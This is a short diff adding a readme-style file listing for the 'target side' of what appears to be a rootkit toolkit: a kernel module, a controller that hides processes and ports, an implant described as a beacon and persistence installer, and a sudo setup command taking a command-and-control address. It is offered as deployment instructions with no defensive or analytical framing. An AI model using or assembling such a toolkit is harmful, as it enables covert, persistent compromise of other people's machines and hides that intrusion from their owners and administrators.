@@ -1,0 +1,9 @@
+TARGET SIDE — copy this whole directory to the target host
+  setup.sh      entry point: does everything below in order
+  *.ko          kernel module (vermagic must equal `uname -r`)
+  ctl           controller: hide/unhide/restore/list/hideport
+  implant       agent: beacon + persistence installer
+  readme.txt    full manual (sections 1-7)
+
+Run:
+  sudo ./setup.sh --c2 <C2_IP>:<PORT> --with-deps
